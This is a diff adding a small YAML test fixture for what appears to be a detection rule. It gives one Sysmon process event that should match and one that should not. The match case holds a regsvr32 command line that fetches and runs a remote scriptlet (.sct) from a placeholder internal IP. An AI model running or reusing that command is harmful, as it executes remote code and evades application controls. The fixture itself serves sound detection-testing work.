@@ -1,0 +1,12 @@
+match:
+- Channel: Microsoft-Windows-Sysmon/Operational
+  EventID: 1
+  Image: C:\Windows\System32\regsvr32.exe
+  CommandLine: regsvr32 /s /n /u /i:http://10.0.0.5/a.sct scrobj.dll
+  ParentImage: C:\Windows\explorer.exe
+nomatch:
+- Channel: Microsoft-Windows-Sysmon/Operational
+  EventID: 1
+  Image: C:\Windows\System32\regsvr32.exe
+  CommandLine: regsvr32 /s C:\Program Files\App\a.dll
+  ParentImage: C:\Windows\explorer.exe
